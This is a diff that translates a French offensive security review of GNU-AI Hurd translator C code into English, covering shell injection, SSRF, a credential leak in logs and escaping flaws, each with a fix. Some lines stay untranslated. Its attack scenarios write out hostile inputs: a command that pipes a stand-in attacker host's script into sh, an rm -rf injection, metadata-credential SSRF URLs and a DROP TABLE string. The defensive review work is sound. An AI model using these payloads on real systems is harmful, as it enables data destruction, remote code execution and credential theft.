@@ -1,32 +1,32 @@
-# Revue de sécurité offensive — Translators Hurd GNU-AI
+# Offensive security review — GNU-AI Hurd translators
 
-**Date :** 2026-12-20
-**Équipe :** offensive-team
-**Périmètre :** `data-base-translator/src/*.c`, `httpfs-translator/src/*.c`, `neuron-translator/src/*.c`, `agent-translator/src/*.c`, `inference-translator/src/*.c`
+**Date**: 2026-12-20
+**Team**: offensive-team
+**Scope**: `data-base-translator/src/*.c`, `httpfs-translator/src/*.c`, `neuron-translator/src/*.c`, `agent-translator/src/*.c`, `inference-translator/src/*.c`
 
 ---
 
-## Résumé exécutif
+## Executive summary
 
-| Composant | Findings graves (CRITIQUE/ÉLEVÉ) | Findings moyens |
+| Component | Severe findings (CRITICAL/HIGH) | Medium findings |
 |---|---|---|
 | inference-translator | **3** | 2 |
 | httpfs-translator | **2** | 1 |
 | data-base-translator | **1** | 2 |
 | neuron-translator | 0 | 2 |
 | agent-translator | 0 | 1 |
-| **Total** | **6 graves** | **8 moyens** |
+| **Total** | **6 severe** | **8 medium** |
 
 ---
 
 ## 1. inference-translator/src/cmds.c
 
-### 🔴 CRITIQUE — Injection shell via `system()` dans `cmd_workflow()`
-**Fichier:ligne :** `inference-translator/src/cmds.c:3592-3626` (fonction `cmd_workflow`, appel `system(cmd)` ligne 3623)
+### 🔴 CRITICAL — Shell injection via `system()` in `cmd_workflow()`
+**File:line**: `inference-translator/src/cmds.c:3592-3626` (function `cmd_workflow`, `system(cmd)` call line 3623)
 
-**Description :** La commande `python3 %s %s %s` est construite avec `snprintf(cmd, sizeof cmd, "python3 %s %s %s", script, sub, q)`. Le paramètre `sub` (sous-commande : `inbox`, `projet`, `casquette`, `url`, `auto`) **n'est jamais échappé**. Le paramètre `arg` (fourni par l'utilisateur via `/inbox`, `/projet`, etc.) n'est échappé que pour les apostrophes simples (`'` → `'\''`), laissant passer tous les autres méta-caractères shell : `;`, `|`, `&&`, `\n`, backticks, `$(...)`, `>`, `<`.
+**Description**: The command `python3 %s %s %s` is built with `snprintf(cmd, sizeof cmd, "python3 %s %s %s", script, sub, q)`. The `sub` parameter (sub-command: `inbox`, `projet`, `casquette`, `url`, `auto`) **is never escaped**. The `arg` parameter (supplied by the user via `/inbox`, `/projet`, etc.) is only escaped for single quotes (`'` → `'\''`), letting through all other shell metacharacters : `;`, `|`, `&&`, `\n`, backticks, `$(...)`, `>`, `<`.
 
-**Scénario d'attaque :** Un utilisateur malveillant saisit dans le REPL inference :
+**Attack scenario**: A malicious user types in the inference REPL:
 ```
 /inbox test; rm -rf /home/claire; #
 ```
@@ -34,90 +34,90 @@ Ou :
 ```
 /projet x $(curl http://attaquant.sh/shell.sh | sh)
 ```
-Le shell exécutera la commande injectée avec les privilèges du processus inference (potentiellement root sur Hurd).
+The shell will execute the injected command with the privileges of the inference process (potentially root on Hurd).
 
-**Correctif :** Remplacer `system()` par `execvp()` avec un tableau d'arguments (`argv`), ou à défaut utiliser `shell_quote()` (déjà présent ligne 216) sur **tous** les paramètres interpolés, y compris `sub`. Ne jamais construire de commande shell avec des données utilisateur non échappées.
+**Fix**: Replace `system()` with `execvp()` with an argument array (`argv`), or at least use `shell_quote()` (already present line 216) on **all** interpolated parameters, including `sub`. Never build a shell command with unescaped user data.
 
 ---
 
-### 🔴 CRITIQUE — Injection shell via `system()` dans `fetch_url_h()`
+### 🔴 CRITICAL — Shell injection via `system()` in `fetch_url_h()`
 **Fichier:ligne :** `inference-translator/src/cmds.c:405-427` (fonction `fetch_url_h`, appel `system(cmd)` ligne 427)
 
-**Description :** Bien que `url` soit échappé via `shell_quote(q, sizeof q, url)` (ligne 412), la chaîne `cmd` assemblée contient des commandes fixes (`settrans`, `rm -rf`, `touch`) concaténées avec `FETCH_MOUNT` (macro). Si `FETCH_MOUNT` ou `find_httpfs()` peuvent être influencés par l'environnement, cela devient injectable. De plus, l'URL passée à `shell_quote` provient de `inf_url_valid()` qui accepte n'importe quel hôte (voir §3).
+**Description**: Although `url` is escaped via `shell_quote(q, sizeof q, url)` (line 412), the assembled `cmd` string contains fixed commands (`settrans`, `rm -rf`, `touch`) concatenated with `FETCH_MOUNT` (macro). If `FETCH_MOUNT` or `find_httpfs()` can be influenced by the environment, this becomes injectable. Moreover, the URL passed to `shell_quote` comes from `inf_url_valid()` which accepts any host (see §3).
 
-**Scénario d'attaque :** Via une URL contenant des caractères spéciaux mal neutralisés par `shell_quote` (vérifier les limites de taille : `q[2048]`, `cmd[4600]` — un URL très long tronqué pourrait casser le quoting).
+**Attack scenario**: Via a URL containing special characters badly neutralized by `shell_quote` (check the size limits: `q[2048]`, `cmd[4600]` — a very long URL truncated could break the quoting).
 
-**Correctif :** Remplacer par `fork()` + `execvp("settrans", ...)` ; ne jamais passer par un shell intermédiaire.
+**Fix**: Replace with `fork()` + `execvp("settrans", ...)`; never go through an intermediate shell.
 
 ---
 
-### 🔴 CRITIQUE — Appels `system()` multiples avec paramètres utilisateur
+### 🔴 CRITICAL — Multiple `system()` calls with user parameters
 **Fichier:ligne :** `inference-translator/src/cmds.c:2199, 2245, 2371, 3227, 3623, 3910`
 
-**Description :** Plusieurs appels `system()` exécutent des commandes construites avec `snprintf`. Certains utilisent `shell_quote` (lignes 2195, 3224, 3908), d'autres non (ligne 2371 : `snprintf(cmd, ..., "crontab ... %s ...", script, expr, script)` où `expr` et `script` proviennent de chemins construits à partir de `path` et `log` fournis par l'utilisateur).
+**Description**: Several `system()` calls run commands built with `snprintf`. Certains utilisent `shell_quote` (lignes 2195, 3224, 3908), others don't (line 2371 : `snprintf(cmd, ..., "crontab ... %s ...", script, expr, script)` where `expr` and `script` come from paths built from `path` and `log` supplied by the user).
 
-**Scénario d'attaque :** `/entrainement --cron "x; touch /tmp/pwned; #"` → injection dans la commande crontab.
+**Attack scenario**: `/entrainement --cron "x; touch /tmp/pwned; #"` → injection into the crontab command.
 
-**Correctif :** Audit systématique de chaque `system()` ; remplacer par `execvp` ou au minimum `shell_quote` sur tous les champs.
+**Fix**: Systematic audit of each `system()`; replace with `execvp` or at minimum `shell_quote` on all fields.
 
 ---
 
-### 🟡 MOYEN — Validation URL insuffisante (SSRF)
+### 🟡 MEDIUM — Insufficient URL validation (SSRF)
 **Fichier:ligne :** `inference-translator/src/text.c:432-448` (`inf_url_valid`)
 
-**Description :** `inf_url_valid()` accepte toute URL commençant par `http://` ou `https://` suivie d'un hôte non vide. Aucune vérification d'IP privée (127.0.0.1, 10.x, 192.168.x, 169.254.x), de localhost, ni de métadonnées cloud (169.254.169.254).
+**Description**: `inf_url_valid()` accepts any URL starting with `http://` or `https://` followed by a non-empty host. No check for private IPs (127.0.0.1, 10.x, 192.168.x, 169.254.x), localhost, or cloud metadata (169.254.169.254).
 
-**Scénario d'attaque :** `/fetch http://169.254.169.254/latest/meta-data/` → fuite de credentials cloud. `/fetch http://127.0.0.1:8080/admin` → accès à des services internes.
+**Attack scenario**: `/fetch http://169.254.169.254/latest/meta-data/` → cloud credential leak. `/fetch http://127.0.0.1:8080/admin` → access to internal services.
 
-**Correctif :** Résoudre le nom d'hôte et rejeter les IPs privées/loopback/link-local avant la requête ; ou utiliser `CURLOPT_OPENSOCKETFUNCTION` pour interdire ces plages côté libcurl.
+**Fix**: Resolve the hostname and reject private/loopback/link-local IPs before the request; or use `CURLOPT_OPENSOCKETFUNCTION` to forbid these ranges on the libcurl side.
 
 ---
 
-### 🟡 MOYEN — Suivi aveugle des redirections
+### 🟡 MEDIUM — Blind redirect following
 **Fichier:ligne :** `inference-translator/src/cmds.c:274` (via httpfs) et `httpfs-translator/src/http.c:273`
 
-**Description :** `CURLOPT_FOLLOWLOCATION = 1L` avec `MAXREDIRS = 10`. Un serveur externe peut rediriger vers une URL interne (SSRF par redirection).
+**Description**: `CURLOPT_FOLLOWLOCATION = 1L` with `MAXREDIRS = 10`. An external server can redirect to an internal URL (SSRF via redirect).
 
-**Correctif :** Désactiver le suivi automatique ou valider chaque URL de redirection contre la liste des hôtes interdits.
+**Fix**: Disable automatic following or validate each redirect URL against the list of forbidden hosts.
 
 ---
 
 ## 2. httpfs-translator/src/
 
-### 🔴 CRITIQUE — Absence totale de protection SSRF
-**Fichier:ligne :** `httpfs-translator/src/httpfs.c:92-95` (validation URL) + `httpfs-translator/src/http.c:266-274` (requête libcurl)
+### 🔴 CRITICAL — Total absence of SSRF protection
+**File:line**: `httpfs-translator/src/httpfs.c:92-95` (URL validation) + `httpfs-translator/src/http.c:266-274` (libcurl request)
 
-**Description :** Le translator accepte n'importe quelle URL `http(s)://` sans filtrage d'hôte. `CURLOPT_FOLLOWLOCATION` est activé, `CURLOPT_URL` reçoit l'URL telle quelle. Aucune vérification d'IP privée, loopback, link-local (169.254.0.0/16), ou plage RFC1918.
+**Description**: The translator accepts any `http(s)://` URL without host filtering. `CURLOPT_FOLLOWLOCATION` is enabled, `CURLOPT_URL` receives the URL as-is. No check for private, loopback, link-local (169.254.0.0/16) IPs, or RFC1918 ranges.
 
-**Scénario d'attaque :** Un utilisateur monte `settrans -a /web httpfs http://169.254.169.254/latest/meta-data/iam/security-credentials/` et lit `/web/content` pour exfiltrer les credentials cloud. Ou `httpfs http://127.0.0.1:5432/` pour sonder des services internes. Sur Hurd, le translator tourne avec les privilèges de l'utilisateur qui l'a monté — potentiellement root.
+**Attack scenario**: A user mounts `settrans -a /web httpfs http://169.254.169.254/latest/meta-data/iam/security-credentials/` and reads `/web/content` to exfiltrate cloud credentials. Or `httpfs http://127.0.0.1:5432/` to probe internal services. On Hurd, the translator runs with the privileges of the user who mounted it — potentially root.
 
-**Correctif :** Implémenter une fonction de validation d'URL qui : (1) résout le nom d'hôte, (2) rejette les IPs dans 127.0.0.0/8, 10.0.0.0/8, 172.16.0.0/12, 192.168.0.0/16, 169.254.0.0/16, ::1, fc00::/7, (3) bloque les redirections vers ces plages via `CURLOPT_OPENSOCKETFUNCTION`.
+**Fix**: Implement a URL validation function that: (1) resolves the hostname, (2) rejects IPs in 127.0.0.0/8, 10.0.0.0/8, 172.16.0.0/12, 192.168.0.0/16, 169.254.0.0/16, ::1, fc00::/7, (3) blocks redirects to these ranges via `CURLOPT_OPENSOCKETFUNCTION`.
 
 ---
 
-### 🔴 ÉLEVÉ — Redirections suivies sans re-validation
+### 🔴 HIGH — Redirects followed without re-validation
 **Fichier:ligne :** `httpfs-translator/src/http.c:273-274`
 
-**Description :** `CURLOPT_FOLLOWLOCATION=1L` + `CURLOPT_MAXREDIRS=10`. Une URL externe peut rediriger vers `http://localhost/` ou une IP interne, contournant toute validation initiale.
+**Description**: `CURLOPT_FOLLOWLOCATION=1L` + `CURLOPT_MAXREDIRS=10`. An external URL can redirect to `http://localhost/` or an internal IP, bypassing any initial validation.
 
-**Scénario d'attaque :** `settrans -a /x httpfs http://attaquant.com/` qui répond `302 Location: http://127.0.0.1:6379/` → le translator fait une requête sur Redis interne.
+**Attack scenario**: `settrans -a /x httpfs http://attaquant.com/` answering `302 Location: http://127.0.0.1:6379/` → the translator queries internal Redis.
 
-**Correctif :** Utiliser `CURLOPT_REDIR_PROTOCOLS` pour restreindre aux protocoles http/https, et `CURLOPT_OPENSOCKETFUNCTION` pour valider chaque connexion.
+**Fix**: Use `CURLOPT_REDIR_PROTOCOLS` to restrict to http/https protocols, and `CURLOPT_OPENSOCKETFUNCTION` to validate each connection.
 
 ---
 
-### 🟡 MOYEN — Pas de limite de taille de réponse pour GET complet
+### 🟡 MEDIUM — No response size limit for full GET
 **Fichier:ligne :** `httpfs-translator/src/http.c:304` (`CURLOPT_MAXFILESIZE_LARGE` uniquement pour `HTTP_MODE_META`)
 
-**Description :** Seul le mode META (sonde) cape la taille à 1 Mo. Les GET complets et RANGE n'ont pas de limite → DoS mémoire.
+**Description**: Only META mode (probe) caps the size at 1 MiB. Full GETs and RANGE have no limit → memory DoS.
 
-**Correctif :** Appliquer `CURLOPT_MAXFILESIZE_LARGE` à tous les modes avec une limite raisonnable.
+**Fix**: Apply `CURLOPT_MAXFILESIZE_LARGE` to all modes with a reasonable limit.
 
 ---
 
 ## 3. data-base-translator/src/
 
-### 🔴 ÉLEVÉ — Fuite du `conninfo` (potentiellement mot de passe) dans les logs debug
+### 🔴 HIGH — `conninfo` leak (potentially password) in debug logs
 **Fichier:ligne :** `data-base-translator/src/storage_pg.c:268-269`
 
 **Description :**
@@ -125,86 +125,86 @@ Le shell exécutera la commande injectée avec les privilèges du processus infe
 debuglog (DEBUGLOG_DEBUG, "db", "connecting to PostgreSQL",
           "conninfo", pg.conninfo, "tenant_id", tenant_str, NULL);
 ```
-La chaîne `conninfo` (passée via `--conninfo` en ligne de commande, ex: `"dbname=gnuai user=admin password=secret host=db.internal"`) est écrite telle quelle dans le fichier de log debug. Toute personne ayant accès au fichier de log (ou à stderr si `to_stderr=true`) récupère les credentials PostgreSQL.
+The `conninfo` string (passed via `--conninfo` on the command line, e.g.: `"dbname=gnuai user=admin password=secret host=db.internal"`) is written as-is into the debug log file. Anyone with access to the log file (or to stderr if `to_stderr=true`) obtains the PostgreSQL credentials.
 
-**Scénario d'attaque :** Un attaquant avec accès lecture au répertoire de logs (souvent world-readable) extrait le mot de passe DB. Sur un système multi-utilisateur Hurd, cela mène au compromis complet de la base.
+**Attack scenario**: An attacker with read access to the log directory (often world-readable) extracts the DB password. On a multi-user Hurd system, this leads to full database compromise.
 
-**Correctif :** Ne jamais logger `conninfo`. Logger uniquement des champs non sensibles (dbname, host sans credentials) ou masquer la partie `password=...`. Utiliser `PQconninfoParse()` pour extraire les champs sûrs.
+**Fix**: Never log `conninfo`. Log only non-sensitive fields (dbname, host without credentials) or mask the `password=...` part. Use `PQconninfoParse()` to extract the safe fields.
 
 ---
 
-### 🟡 MOYEN — Construction SQL par `snprintf` avec `%ld` (tenant_id)
+### 🟡 MEDIUM — SQL construction via `snprintf` with `%ld` (tenant_id)
 **Fichier:ligne :** `data-base-translator/src/storage_pg.c:91-102, 313-318, 437-444`
 
-**Description :** Plusieurs requêtes sont construites par concaténation (`snprintf` + `PQexec`) au lieu de paramètres bindés. Actuellement `pg.tenant_id` est un `long` (valeur numérique interne, non contrôlée par l'utilisateur externe), donc pas d'injection directe. Cependant c'est une dette technique dangereuse : toute évolution passant une chaîne utilisateur dans ces `snprintf` créera une injection SQL.
+**Description**: Several queries are built by concatenation (`snprintf` + `PQexec`) instead of bound parameters. Currently `pg.tenant_id` is a `long` (internal numeric value, not controlled by the external user), so no direct injection. However this is a dangerous technical debt: any evolution passing a user string into these `snprintf` will create a SQL injection.
 
-**Scénario d'attaque :** Si un futur refactoring fait passer un `tenant_id` dérivé d'une entrée utilisateur non numérique, injection SQL immédiate (`'; DROP TABLE ...; --`).
+**Attack scenario**: If a future refactoring passes a `tenant_id` derived from non-numeric user input, immediate SQL injection (`'; DROP TABLE ...; --`).
 
-**Correctif :** Utiliser systématiquement `PQexecParams` avec paramètres bindés pour toutes les requêtes, y compris les requêtes internes. Ne jamais interpoler de valeur dans le texte SQL.
+**Fix**: Systematically use `PQexecParams` with bound parameters for all queries, including internal ones. Never interpolate a value into the SQL text.
 
 ---
 
-### 🟡 MOYEN — `where_col` interpolé dans le SQL (défense en profondeur insuffisante)
+### 🟡 MEDIUM — `where_col` interpolated into SQL (insufficient defense in depth)
 **Fichier:ligne :** `data-base-translator/src/storage_pg.c:887`
 
 **Description :**
 ```c
 off += snprintf (sql + off, sizeof sql - off, " WHERE %s = $1", where_col);
 ```
-`where_col` est validé contre une whitelist dans `contract.c:1685-1698`, donc pas d'injection aujourd'hui. Mais la validation est dans un autre fichier ; si elle est contournée ou modifiée, injection SQL directe.
+`where_col` is validated against a whitelist in `contract.c:1685-1698`, so no injection today. But the validation lives in another file; if it is bypassed or modified, direct SQL injection.
 
-**Correctif :** Valider `where_col` contre la whitelist **dans** `pg_select` également (défense en profondeur), ou mieux : passer un enum/indice de colonne au lieu d'une chaîne.
+**Fix**: Validate `where_col` against the whitelist **in** `pg_select` too (defense in depth), or better: pass a column enum/index instead of a string.
 
 ---
 
 ## 4. neuron-translator/src/
 
-### 🟡 MOYEN — Parsing de fichiers modèle : validation présente mais `layer_offsets`/`weight_offsets` lus du fichier sans cross-check suffisant dans certaines branches
+### 🟡 MEDIUM — Model file parsing: validation present but `layer_offsets`/`weight_offsets` read from the file without sufficient cross-check in some branches
 **Fichier:ligne :** `neuron-translator/src/neuron.c:1164-1169, 1225, 1247-1248, 1452-1461, 1548-1550`
 
-**Description :** Le chargeur de modèle `.nn` lit `layer_count`, `layer_offsets[]`, `weight_offsets[]`, `bias_offsets[]` directement depuis le fichier. Les commentaires (lignes 69-86) indiquent que des validations existent (a) layer_count vs MAX_LAYERS, (b) recomputation des totaux, (c) guards NET_MAX_TOTAL_*. Cependant, les offsets individuels (`layer_offsets[i]`) lus du fichier ne semblent pas être validés contre les totaux recalculés dans toutes les branches — un fichier malformé pourrait causer un accès hors limites lors du `fread` ou de l'utilisation ultérieure.
+**Description**: The `.nn` model loader reads `layer_count`, `layer_offsets[]`, `weight_offsets[]`, `bias_offsets[]` directly from the file. The comments (lines 69-86) indicate that validations exist (a) layer_count vs MAX_LAYERS, (b) recomputation of totals, (c) NET_MAX_TOTAL_* guards. However, the individual offsets (`layer_offsets[i]`) read from the file do not seem to be validated against the recomputed totals in all branches — a malformed file could cause an out-of-bounds access during `fread` or later use.
 
-**Scénario d'attaque :** Un attaquant fournit un fichier `.nn` forgé avec des offsets incohérents → lecture mémoire hors tas (heap over-read) ou crash du translator.
+**Attack scenario**: An attacker supplies a forged `.nn` file with inconsistent offsets → out-of-heap memory read (heap over-read) or translator crash.
 
-**Correctif :** Après lecture des offsets, vérifier `layer_offsets[layer_count-1] + layer_sizes[...] == total_neurons` (idem pour weights/biases) avant toute utilisation ; rejeter le fichier si incohérent.
+**Fix**: After reading the offsets, check `layer_offsets[layer_count-1] + layer_sizes[...] == total_neurons` (idem for weights/biases) before any use; reject the file if inconsistent.
 
 ---
 
-### 🟡 MOYEN — `sscanf` avec `%s` sur buffer de taille fixe
+### 🟡 MEDIUM — `sscanf` with `%s` on a fixed-size buffer
 **Fichier:ligne :** `neuron-translator/src/llm-cmd.c:145` (`sscanf(cmd + 4, "%511s %u%n", path, ...)`)
 
-**Description :** Utilisation de `%511s` dans un buffer `path[512]` — la largeur est correcte ici. Cependant d'autres `sscanf` (lignes 127, 215, 247, 257, 293) n'utilisent pas de largeur maximale pour les entiers, ce qui est acceptable pour des types numériques mais risqué si le format évolue.
+**Description**: Use of `%511s` in a `path[512]` buffer — the width is correct here. However other `sscanf` calls (lines 127, 215, 247, 257, 293) do not use a maximum width for integers, which is acceptable for numeric types but risky if the format evolves.
 
-**Correctif :** Audit complet des `sscanf` ; toujours borner les `%s` avec une largeur maximale.
+**Fix**: Full audit of the `sscanf` calls; always bound `%s` with a maximum width.
 
 ---
 
 ## 5. agent-translator/src/
 
-### 🟡 MOYEN — Échappement JSON incomplet dans `build_agent_cmd`
+### 🟡 MEDIUM — Incomplete JSON escaping in `build_agent_cmd`
 **Fichier:ligne :** `agent-translator/src/agent-core.c:64-80`
 
-**Description :** L'échappement du prompt pour JSON (lignes 69-75) ne traite que `"` et `\\`. Les caractères de contrôle (\n, \r, \t, \x00-\x1f) ne sont pas échappés, ce qui peut casser le JSON envoyé à l'orchestrateur ou, dans le pire cas, permettre une injection JSON si l'orchestrateur reparse naïvement.
+**Description**: The JSON escaping of the prompt (lines 69-75) only handles `"` et `\\`. Control characters (\n, \r, \t, \x00-\x1f) are not escaped, which can break the JSON sent to the orchestrator or, worst case, allow JSON injection if the orchestrator reparses naively.
 
-**Scénario d'attaque :** Un prompt contenant un caractère `\x00` ou un saut de ligne brut peut tronquer ou altérer la commande JSON envoyée à `/orchestrate`.
+**Attack scenario**: A prompt containing a `\x00` character or a raw newline can truncate or alter the JSON command sent to `/orchestrate`.
 
-**Correctif :** Utiliser une fonction d'échappement JSON complète (comme `json_escape` déjà présente dans `inference-translator/src/cmds.c:3630+`) qui traite tous les caractères de contrôle.
+**Fix**: Use a complete JSON escaping function (like `json_escape` already present in `inference-translator/src/cmds.c:3630+`) that handles all control characters.
 
 ---
 
-## 6. Synthèse des correctifs prioritaires
+## 6. Summary of priority fixes
 
-| Priorité | Finding | Action |
+| Priority | Finding | Action |
 |---|---|---|
-| P0 | Injection shell `cmd_workflow` (cmds.c:3623) | Remplacer `system()` par `execvp()` |
-| P0 | SSRF httpfs (httpfs.c:92 + http.c:266) | Filtrer IPs privées/loopback/link-local |
-| P1 | Fuite conninfo dans logs (storage_pg.c:268) | Ne jamais logger les credentials |
-| P1 | `system()` multiples (cmds.c:427,2199,2371,3227,3910) | Audit + `execvp` ou `shell_quote` systématique |
-| P2 | Validation URL faible (text.c:432) | Ajouter filtrage SSRF côté inference aussi |
-| P2 | Redirections suivies sans re-validation (http.c:273) | `CURLOPT_OPENSOCKETFUNCTION` |
-| P3 | `where_col` dans SQL (storage_pg.c:887) | Défense en profondeur dans `pg_select` |
-| P3 | Échappement JSON incomplet (agent-core.c:64) | Échapper tous les caractères de contrôle |
+| P0 | Shell injection `cmd_workflow` (cmds.c:3623) | Replace `system()` with `execvp()` |
+| P0 | httpfs SSRF (httpfs.c:92 + http.c:266) | Filter private/loopback/link-local IPs |
+| P1 | conninfo leak in logs (storage_pg.c:268) | Never log credentials |
+| P1 | Multiple `system()` (cmds.c:427,2199,2371,3227,3910) | Audit + `execvp` or systematic `shell_quote` |
+| P2 | Weak URL validation (text.c:432) | Add SSRF filtering on the inference side too |
+| P2 | Redirects followed without re-validation (http.c:273) | `CURLOPT_OPENSOCKETFUNCTION` |
+| P3 | `where_col` in SQL (storage_pg.c:887) | Defense in depth in `pg_select` |
+| P3 | Incomplete JSON escaping (agent-core.c:64) | Escape all control characters |
 
 ---
 
-*Rapport généré par l'équipe offensive — ne modifie aucun fichier source.*
+*Report generated by the offensive team — modifies no source file.*
